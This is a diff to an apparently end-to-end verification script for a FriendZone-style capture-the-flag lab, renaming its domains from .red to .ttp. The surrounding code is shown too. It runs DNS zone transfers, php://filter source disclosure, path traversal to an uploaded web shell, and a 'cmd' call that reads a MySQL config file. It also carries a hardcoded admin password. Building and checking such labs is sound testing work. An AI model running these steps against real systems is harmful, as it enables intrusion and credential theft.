@@ -109,7 +109,7 @@ def check_smb_netbios_port() -> None:
 
 def check_normal_business_and_rabbitholes() -> None:
     r = requests.get(f"http://{TARGET_HOST}:{HTTP_PORT}/", timeout=10)
-    assert r.status_code == 200 and "friendzoneportal.red" in r.text
+    assert r.status_code == 200 and "friendzoneportal.ttp" in r.text
 
     r_rob = requests.get(f"http://{TARGET_HOST}:{HTTP_PORT}/robots.txt", timeout=10)
     assert r_rob.status_code == 200 and "seriously" in r_rob.text
@@ -117,20 +117,20 @@ def check_normal_business_and_rabbitholes() -> None:
     r_wp = requests.get(f"http://{TARGET_HOST}:{HTTP_PORT}/wordpress/", timeout=10)
     assert r_wp.status_code == 200
 
-    r_fz = https_req("GET", "friendzone.red", "/")
+    r_fz = https_req("GET", "friendzone.ttp", "/")
     assert r_fz.status_code == 200 and "FriendZone" in r_fz.text
-    assert https_req("GET", "friendzone.red", "/welcome.jpg").status_code == 200
+    assert https_req("GET", "friendzone.ttp", "/welcome.jpg").status_code == 200
 
-    r_js = https_req("GET", "friendzone.red", "/js/js/")
+    r_js = https_req("GET", "friendzone.ttp", "/js/js/")
     assert r_js.status_code == 200 and "times and zones" in r_js.text
 
-    r_portal = https_req("GET", "friendzoneportal.red", "/")
+    r_portal = https_req("GET", "friendzoneportal.ttp", "/")
     assert r_portal.status_code == 200 and "FriendZone Portal" in r_portal.text
-    assert https_req("GET", "friendzoneportal.red", "/popcorn.gif").status_code == 200
+    assert https_req("GET", "friendzoneportal.ttp", "/popcorn.gif").status_code == 200
 
     r_padmin_bad = https_req(
         "POST",
-        "admin.friendzoneportal.red",
+        "admin.friendzoneportal.ttp",
         "/login.php",
         data={"username": "admin", "password": "wrongpassword"},
     )
@@ -138,26 +138,26 @@ def check_normal_business_and_rabbitholes() -> None:
 
     r_padmin = https_req(
         "POST",
-        "admin.friendzoneportal.red",
+        "admin.friendzoneportal.ttp",
         "/login.php",
         data={"username": "admin", "password": "WORKWORKHhallelujah@#"},
     )
     assert r_padmin.status_code == 200 and "not developed yet" in r_padmin.text
 
-    r_up_idx = https_req("GET", "uploads.friendzone.red", "/")
+    r_up_idx = https_req("GET", "uploads.friendzone.ttp", "/")
     assert r_up_idx.status_code == 200 and 'type="hidden" name="image"' in r_up_idx.text
-    assert https_req("GET", "uploads.friendzone.red", "/files/").status_code in (200, 403)
+    assert https_req("GET", "uploads.friendzone.ttp", "/files/").status_code in (200, 403)
 
-    r_up_get = https_req("GET", "uploads.friendzone.red", "/upload.php")
+    r_up_get = https_req("GET", "uploads.friendzone.ttp", "/upload.php")
     assert r_up_get.status_code == 200 and "HOOOOOOMAN" in r_up_get.text
 
-    r_up_post = https_req("POST", "uploads.friendzone.red", "/upload.php", data={"image": ""})
+    r_up_post = https_req("POST", "uploads.friendzone.ttp", "/upload.php", data={"image": ""})
     assert r_up_post.status_code == 200 and "Uploaded successfully" in r_up_post.text
 
-    for dead_vhost in ("hr.friendzone.red", "files.friendzoneportal.red", "imports.friendzoneportal.red", "vpn.friendzoneportal.red"):
+    for dead_vhost in ("hr.friendzone.ttp", "files.friendzoneportal.ttp", "imports.friendzoneportal.ttp", "vpn.friendzoneportal.ttp"):
         assert https_req("GET", dead_vhost, "/").status_code == 404, f"{dead_vhost} expected 404"
 
-    r_unauth = https_req("GET", "administrator1.friendzone.red", "/dashboard.php")
+    r_unauth = https_req("GET", "administrator1.friendzone.ttp", "/dashboard.php")
     assert r_unauth.status_code == 200 and "please login" in r_unauth.text
     print("[PASS] Normal business pages, rabbit holes, negative logins, and unauth boundary verified")
 
@@ -167,33 +167,33 @@ def check_tls_and_dns() -> None:
     ctx.check_hostname = False
     ctx.verify_mode = ssl.CERT_NONE
     with socket.create_connection((TARGET_HOST, HTTPS_PORT), timeout=10) as sock:
-        with ctx.wrap_socket(sock, server_hostname="friendzone.red"):
+        with ctx.wrap_socket(sock, server_hostname="friendzone.ttp"):
             pass
 
     out = subprocess.check_output(
-        ["openssl", "s_client", "-connect", f"{TARGET_HOST}:{HTTPS_PORT}", "-servername", "friendzone.red"],
+        ["openssl", "s_client", "-connect", f"{TARGET_HOST}:{HTTPS_PORT}", "-servername", "friendzone.ttp"],
         input="",
         stderr=subprocess.DEVNULL,
         text=True,
         timeout=10,
     )
-    assert "CN=friendzone.red" in out or "CN = friendzone.red" in out, "TLS cert CN=friendzone.red not found"
+    assert "CN=friendzone.ttp" in out or "CN = friendzone.ttp" in out, "TLS cert CN=friendzone.ttp not found"
 
     axfr1 = subprocess.check_output(
-        ["dig", "axfr", "friendzone.red", f"@{TARGET_HOST}", "-p", str(DNS_PORT)],
+        ["dig", "axfr", "friendzone.ttp", f"@{TARGET_HOST}", "-p", str(DNS_PORT)],
         text=True,
         timeout=10,
     )
-    assert "administrator1.friendzone.red." in axfr1
-    assert "uploads.friendzone.red." in axfr1
+    assert "administrator1.friendzone.ttp." in axfr1
+    assert "uploads.friendzone.ttp." in axfr1
 
     axfr2 = subprocess.check_output(
-        ["dig", "axfr", "friendzoneportal.red", f"@{TARGET_HOST}", "-p", str(DNS_PORT)],
+        ["dig", "axfr", "friendzoneportal.ttp", f"@{TARGET_HOST}", "-p", str(DNS_PORT)],
         text=True,
         timeout=10,
     )
-    assert "admin.friendzoneportal.red." in axfr2
-    print("[PASS] TLS CN=friendzone.red and DNS AXFR zone transfers verified")
+    assert "admin.friendzoneportal.ttp." in axfr2
+    print("[PASS] TLS CN=friendzone.ttp and DNS AXFR zone transfers verified")
 
 
 def _extract_b64_php_source(html: str, marker: str) -> str:
@@ -266,7 +266,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         sess = requests.Session()
         r_bad_login = sess.post(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/login.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             data={"username": "admin", "password": "wrongpassword"},
             verify=False,
             timeout=10,
@@ -275,7 +275,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
 
         r_login = sess.post(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/login.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             data={"username": "admin", "password": admin_pass},
             verify=False,
             timeout=10,
@@ -284,7 +284,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
 
         r_dash_ts = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php?image_id=a.jpg&pagename=timestamp",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             verify=False,
             timeout=10,
         )
@@ -293,7 +293,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         # Verify php://filter source disclosure on both timestamp and dashboard
         r_lfi_ts = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             params={"image_id": "a.jpg", "pagename": "php://filter/convert.base64-encode/resource=timestamp"},
             verify=False,
             timeout=10,
@@ -302,7 +302,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
 
         r_lfi_dash = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             params={"image_id": "a.jpg", "pagename": "php://filter/convert.base64-encode/resource=dashboard"},
             verify=False,
             timeout=10,
@@ -312,7 +312,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         # Verify the Web execution boundary without exposing the friend user's Flag.
         r_identity = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             params={
                 "image_id": "a.jpg",
                 "pagename": f"../../../etc/Development/{shell_name}",
@@ -328,7 +328,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         # Verify www-data cannot read /root/root.txt or write /usr/lib/python3.12/os.py
         r_bounds = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             params={
                 "image_id": "a.jpg",
                 "pagename": f"../../../etc/Development/{shell_name}",
@@ -345,7 +345,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         # Read /var/www/mysql_data.conf
         r_conf = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php",
-            headers={"Host": "administrator1.friendzone.red"},
+            headers={"Host": "administrator1.friendzone.ttp"},
             params={"image_id": "a.jpg", "pagename": f"../../../etc/Development/{shell_name}", "cmd": "cat /var/www/mysql_data.conf"},
             verify=False,
             timeout=10,
